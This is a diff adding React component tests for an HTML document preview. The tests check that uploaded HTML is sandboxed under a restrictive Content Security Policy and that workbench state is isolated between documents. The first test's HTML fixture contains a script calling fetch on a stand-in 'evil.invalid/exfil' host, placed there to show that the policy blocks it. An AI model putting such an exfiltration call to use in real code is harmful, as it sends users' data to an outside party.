@@ -1,3 +1,4 @@
+import { QueryClient, QueryClientProvider } from "@tanstack/react-query";
 import {
   documentSeeds,
   createDocumentTestRuntime,
@@ -5,9 +6,11 @@ import {
   seedUploadedDocument,
 } from "@/test/document-scenarios";
 import { fireEvent, render, screen, waitFor } from "@testing-library/react";
+import { StrictMode } from "react";
 import { beforeEach, describe, expect, it, vi } from "vitest";
 
 import type { TeamHubClient } from "@/features/teamhub/teamhub-client";
+import { TeamHubRuntimeProvider } from "@/features/teamhub/teamhub-runtime";
 import type { TeamHubDocumentPreviewSession } from "@/features/teamhub/teamhub-types";
 import type { TestTeamHubRuntime } from "@/test/teamhub-test-runtime";
 import {
@@ -16,6 +19,10 @@ import {
 } from "@/test/teamhub-test-server";
 
 import { setOfficePreviewAdapterForTest } from "@/features/rooms/files/office-preview-adapter-loader";
+import {
+  clearHtmlViewportPreferences,
+  readHtmlViewportPreset,
+} from "@/features/rooms/files/html-artifact-workbench-lingerx/html-viewport-preference";
 import { DocumentVersionPreview } from "./document-version-preview";
 import { rememberUploadedImage } from "../files/uploaded-image-preview";
 import { teamHubData } from "@/features/teamhub/teamhub-api";
@@ -196,6 +203,175 @@ describe("Document Version media preview", () => {
       }
     },
   );
+
+  it("forwards documentId and versionId to HtmlArtifactWorkbench for CSP srcDoc instrumentation, folder resource rewriting, and viewport persistence", async () => {
+    clearHtmlViewportPreferences();
+    const { runtime } = await mediaDocument("standalone-html-csp");
+    const htmlPayload =
+      '<!doctype html><html><head><title>Standalone</title></head><body><main>Standalone HTML<img alt="Logo" src="./logo.png"></main><script>fetch("https://evil.invalid/exfil");</script></body></html>';
+    const document = await seedRoomUpload(runtime, "standalone-html-upload", {
+      file: new File([htmlPayload], "standalone.html", { type: "text/html" }),
+      representationFormat: "html",
+    });
+    let sessionSeq = 0;
+    runtime.server.on(
+      "POST",
+      "/v0/document-versions/{documentVersionId}/preview-sessions",
+      () => ({
+        expires_at: "2026-09-07T12:00:00Z",
+        preview_url: `http://127.0.0.1:8089/v0/document-previews/standalone-tok-${++sessionSeq}/standalone.html`,
+      }),
+    );
+
+    const queryClient = new QueryClient({
+      defaultOptions: { queries: { retry: false } },
+    });
+    const downloadSpy = vi.spyOn(runtime.client, "downloadDocumentVersion");
+    const view = render(
+      <StrictMode>
+        <QueryClientProvider client={queryClient}>
+          <TeamHubRuntimeProvider runtime={runtime}>
+            <DocumentVersionPreview
+              client={runtime.client}
+              document={document}
+            />
+          </TeamHubRuntimeProvider>
+        </QueryClientProvider>
+      </StrictMode>,
+    );
+
+    const frame = await screen.findByTitle("Preview standalone.html");
+    await waitFor(() => {
+      const srcDoc = frame.getAttribute("srcdoc") ?? "";
+      expect(srcDoc).toContain("connect-src 'none'");
+      expect(srcDoc).toContain("frame-src 'none'");
+      expect(srcDoc).toContain("object-src 'none'");
+      expect(srcDoc).toContain("form-action 'none'");
+      expect(srcDoc).toContain(
+        "img-src http://127.0.0.1:8089/v0/document-previews/standalone-tok-1/ data: blob: https:",
+      );
+      expect(srcDoc).toContain(
+        'src="http://127.0.0.1:8089/v0/document-previews/standalone-tok-1/logo.png"',
+      );
+      expect(srcDoc).toContain("<main>Standalone HTML");
+      expect(srcDoc).toContain('type:"bridge-init"');
+    });
+    expect(frame).toHaveAttribute("sandbox", "allow-scripts");
+    expect(downloadSpy).toHaveBeenCalledWith(
+      document.current_version!.id,
+      expect.objectContaining({
+        expectedSizeBytes: new TextEncoder().encode(htmlPayload).byteLength,
+      }),
+    );
+
+    // Viewport preset persists under document.id and Annotate mode uses instrumented picking (no fallback overlay).
+    fireEvent.click(screen.getByRole("radio", { name: "Tablet" }));
+    expect(readHtmlViewportPreset(undefined, document.id)).toBe("tablet");
+    fireEvent.click(screen.getByTestId("html-workbench-mode-annotate"));
+    expect(screen.queryByTestId("html-workbench-fallback-overlay")).toBeNull();
+
+    // Expired preview session refresh rotates the session token in srcDoc cleanly.
+    const refreshBtn = await screen.findByRole("button", {
+      name: "Refresh preview",
+    });
+    fireEvent.click(refreshBtn);
+    await waitFor(() => {
+      const refreshedFrame = screen.getByTitle("Preview standalone.html");
+      const refreshedSrcDoc = refreshedFrame.getAttribute("srcdoc") ?? "";
+      expect(refreshedSrcDoc).toContain(
+        "img-src http://127.0.0.1:8089/v0/document-previews/standalone-tok-2/ data: blob: https:",
+      );
+      expect(refreshedSrcDoc).toContain(
+        'src="http://127.0.0.1:8089/v0/document-previews/standalone-tok-2/logo.png"',
+      );
+    });
+
+    view.unmount();
+    clearHtmlViewportPreferences();
+  });
+
+  it("isolates HTML workbench preview state when switching from document A to document B", async () => {
+    clearHtmlViewportPreferences();
+    const { runtime } = await mediaDocument("cross-doc-isolation");
+    const docA = await seedRoomUpload(runtime, "cross-doc-a", {
+      file: new File(
+        ["<html><body><h1>Doc A</h1></body></html>"],
+        "doc-a.html",
+        {
+          type: "text/html",
+        },
+      ),
+      representationFormat: "html",
+    });
+    const docB = await seedRoomUpload(runtime, "cross-doc-b", {
+      file: new File(
+        ["<html><body><h1>Doc B</h1></body></html>"],
+        "doc-b.html",
+        {
+          type: "text/html",
+        },
+      ),
+      representationFormat: "html",
+    });
+    runtime.server.on(
+      "POST",
+      "/v0/document-versions/{documentVersionId}/preview-sessions",
+      ({ params }) => ({
+        expires_at: "2030-01-01T00:00:00Z",
+        preview_url: `http://127.0.0.1:8089/v0/document-previews/tok-${params.documentVersionId}/index.html`,
+      }),
+    );
+
+    const queryClient = new QueryClient({
+      defaultOptions: { queries: { retry: false } },
+    });
+    const renderDoc = (doc: typeof docA) => (
+      <StrictMode>
+        <QueryClientProvider client={queryClient}>
+          <TeamHubRuntimeProvider runtime={runtime}>
+            <DocumentVersionPreview client={runtime.client} document={doc} />
+          </TeamHubRuntimeProvider>
+        </QueryClientProvider>
+      </StrictMode>
+    );
+
+    const view = render(renderDoc(docA));
+    const frameA = await screen.findByTitle("Preview doc-a.html");
+    await waitFor(() => {
+      expect(frameA.getAttribute("srcdoc")).toContain("<h1>Doc A</h1>");
+    });
+
+    // Enter Annotate mode and select Tablet preset on document A.
+    fireEvent.click(screen.getByTestId("html-workbench-mode-annotate"));
+    fireEvent.click(screen.getByRole("radio", { name: "Tablet" }));
+    expect(screen.getByTestId("html-artifact-workbench")).toHaveAttribute(
+      "data-html-workbench-mode",
+      "annotate",
+    );
+    expect(screen.getByTestId("html-artifact-workbench")).toHaveAttribute(
+      "data-html-workbench-preset",
+      "tablet",
+    );
+
+    // Switch to document B inside the same mounted DocumentVersionPreview:
+    // workbench state resets cleanly to view mode and document B's default preset/srcdoc.
+    view.rerender(renderDoc(docB));
+    const frameB = await screen.findByTitle("Preview doc-b.html");
+    await waitFor(() => {
+      expect(frameB.getAttribute("srcdoc")).toContain("<h1>Doc B</h1>");
+    });
+    expect(screen.getByTestId("html-artifact-workbench")).toHaveAttribute(
+      "data-html-workbench-mode",
+      "view",
+    );
+    expect(screen.getByTestId("html-artifact-workbench")).toHaveAttribute(
+      "data-html-workbench-preset",
+      "auto",
+    );
+
+    view.unmount();
+    clearHtmlViewportPreferences();
+  });
 
   it("loads the selected immutable Version through the canonical Document API", async () => {
     const { document, initialVersion, runtime } =
